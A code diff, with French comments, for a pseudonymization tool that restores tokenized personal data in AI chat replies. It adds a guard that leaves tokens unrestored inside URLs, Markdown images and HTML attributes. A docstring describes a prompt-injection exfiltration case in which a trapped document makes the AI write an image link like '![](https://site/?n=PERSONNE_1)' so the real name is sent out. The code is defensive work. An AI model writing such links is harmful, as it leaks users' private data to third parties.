@@ -40,6 +40,8 @@ class Restauration:
     inconnus: list[str] = field(default_factory=list)
     # Jetons reconnus sous une forme déformée. À montrer à l'utilisateur pour vérification.
     approximatifs: list[str] = field(default_factory=list)
+    # Jetons laissés tels quels parce qu'ils sont dans une adresse (voir `_bloque_par_un_lien`).
+    liens: list[str] = field(default_factory=list)
 
 
 def _libre(debut: int, fin: int, detections: list[Detection]) -> bool:
@@ -70,6 +72,21 @@ def _regles_projet(texte: str, table: Table) -> list[Detection]:
     return retenues
 
 
+def _valeurs_connues(table: Table) -> tuple[re.Pattern | None, dict[str, str]]:
+    """Le motif qui retrouve les valeurs de la table, gardé tant que la table ne change pas."""
+    etat = table.etat()
+    if table.recherche is None or table.recherche[0] != etat:
+        par_valeur: dict[str, str] = {}
+        for type_, valeur in sorted(table.valeurs(), key=lambda tv: -len(tv[1])):
+            if len(valeur) >= 3 and valeur not in par_valeur and not table.est_ignoree(valeur):
+                par_valeur[valeur] = type_
+        motif = None
+        if par_valeur:
+            motif = re.compile(rf"(?<![\w-])(?:{'|'.join(re.escape(v) for v in par_valeur)})(?![\w-])")
+        table.recherche = (etat, motif, par_valeur)
+    return table.recherche[1:]
+
+
 def analyser(
     texte: str, detecteur: Detecteur, table: Table, en_clair: frozenset[str] = frozenset()
 ) -> list[Detection]:
@@ -84,14 +101,8 @@ def analyser(
     detections = _regles_projet(texte, table)
     detections += [d for d in detecteur.detecter(texte) if _libre(d.debut, d.fin, detections)]
     detections = [d for d in detections if not table.est_ignoree(texte[d.debut : d.fin])]
-    par_valeur: dict[str, str] = {}
-    for type_, valeur in sorted(table.valeurs(), key=lambda tv: -len(tv[1])):
-        if len(valeur) >= 3 and valeur not in par_valeur and not table.est_ignoree(valeur):
-            par_valeur[valeur] = type_
-    if par_valeur:
-        motif = re.compile(
-            rf"(?<![\w-])(?:{'|'.join(re.escape(v) for v in par_valeur)})(?![\w-])"
-        )
+    motif, par_valeur = _valeurs_connues(table)
+    if motif:
         for m in motif.finditer(texte):
             if _libre(m.start(), m.end(), detections):
                 detections.append(Detection(m.start(), m.end(), par_valeur[m.group(0)], 1.0, "table"))
@@ -159,13 +170,58 @@ def _motif_tolerant(types: list[str]) -> re.Pattern | None:
     return re.compile(texte, re.IGNORECASE) if texte else None
 
 
-def restaurer(texte: str, table: Table) -> Restauration:
-    """Remet les vraies valeurs à la place des jetons, même déformés."""
-    return restaurer_avec_positions(texte, table)[0]
+# Ce qu'un outil de discussion peut ouvrir : cible d'un lien ou d'une image Markdown, attribut HTML,
+# adresse entre chevrons ou nue, adresse dont le début est lui-même un jeton. Jamais plus loin que la ligne.
+_JETON_ADRESSE = r"\[?(?:URL|MACHINE|IP)[ _-]{0,2}\d+\]?"
+_ADRESSE = re.compile(
+    r"\]\([^)\n]*\S*"
+    r"|\b(?:src|srcset|href|poster)[ \t]*=[ \t]*(?:\"[^\"\n]*|'[^'\n]*|[^\s>]*)"
+    r"|\burl\([^)\n]*"
+    rf"|<(?:(?:https?:)?//|{_JETON_ADRESSE})[^>\n]*"
+    r"|(?:\b[a-z][a-z0-9+.-]*:)?//[^\s\"<>]*"
+    r"|\b(?:mailto|tel):[^\s\"<>]*"
+    r"|\bwww\.[^\s\"<>]*"
+    rf"|(?<!\w){_JETON_ADRESSE}[/?#][^\s\"<>]*",
+    re.IGNORECASE,
+)
+# Le jeton qui est l'adresse elle-même (« https://MACHINE_1/aide », « mailto:MAIL_1 ») peut revenir :
+# ouvrir ce lien n'apprend rien à un tiers.
+_TETE = re.compile(
+    r"(?:\]\([ \t]*<?|\w+[ \t]*=[ \t]*[\"']?|url\([\"']?|<)?(https?://|mailto:|tel:)?", re.IGNORECASE
+)
+_TYPES_TETE = {"mailto:": {"MAIL"}, "tel:": {"TELEPHONE"}}
+_FIN_DE_TETE = re.compile(r"$|[/?#)>\s\"'|,;*`]|:\d|[.:](?=\s)")
 
 
-def restaurer_avec_positions(texte: str, table: Table) -> tuple[Restauration, list[Remplacement]]:
+def _bloque_par_un_lien(texte: str, debut: int, fin: int, type_: str, adresses: list[tuple[int, int]]) -> bool:
+    """Vrai si remettre la valeur ici la ferait partir vers le site visé par l'adresse.
+
+    Un document piégé peut demander à l'IA d'écrire « ![](https://site/?n=PERSONNE_1) » : l'outil de
+    discussion charge l'image tout seul, et le site reçoit le vrai nom.
+    """
+    adresse = next((a for a, b in adresses if a <= debut < b), None)
+    if adresse is None:
+        return False
+    tete = _TETE.fullmatch(texte, adresse, debut)
+    permis = _TYPES_TETE.get((tete[1] or "").lower(), {"MACHINE", "IP", "URL"}) if tete else set()
+    return type_ not in permis or not _FIN_DE_TETE.match(texte, fin)
+
+
+def restaurer(texte: str, table: Table, *, proteger_liens: bool = False, avant: str = "") -> Restauration:
+    """Remet les vraies valeurs à la place des jetons, même déformés.
+
+    `proteger_liens` : laisse les jetons placés dans une adresse. `avant` : le début de la ligne déjà
+    rendu, quand la réponse arrive par morceaux.
+    """
+    return restaurer_avec_positions(texte, table, proteger_liens, avant)[0]
+
+
+def restaurer_avec_positions(
+    texte: str, table: Table, proteger_liens: bool = False, avant: str = ""
+) -> tuple[Restauration, list[Remplacement]]:
     """Comme `restaurer`, et rend aussi où chaque valeur revient : utile pour un fichier mis en forme."""
+    entier, decalage = avant + texte, len(avant)
+    adresses = [m.span() for m in _ADRESSE.finditer(entier)] if proteger_liens else []
     resultat = Restauration(texte)
     types = {re.sub(r"[ _-]", "", t).upper(): t for t in table.types()}
     remplacements: list[Remplacement] = []
@@ -176,13 +232,17 @@ def restaurer_avec_positions(texte: str, table: Table) -> tuple[Restauration, li
         valeur = table.valeur(type_, int(m.group(3)))
         if valeur is None:
             continue
+        if _bloque_par_un_lien(entier, decalage + m.start(), decalage + m.end(), type_, adresses):
+            resultat.liens.append(m.group(0))
+            continue
         if m.group(0) not in (jeton, f"[{jeton}]"):
             resultat.approximatifs.append(m.group(0))
         remplacements.append((m.start(), m.end(), valeur))
     resultat.texte = appliquer(texte, remplacements)
     # Ce qui ressemble encore à un jeton après restauration n'est pas dans la table.
     connus = set(types.values())
+    bloques = {j.strip("[]") for j in resultat.liens}
     for m in _FORME_EXACTE.finditer(resultat.texte):
-        if m.group(1) in connus and m.group(0) not in resultat.inconnus:
+        if m.group(1) in connus and m.group(0) not in resultat.inconnus and m.group(0) not in bloques:
             resultat.inconnus.append(m.group(0))
     return resultat, remplacements
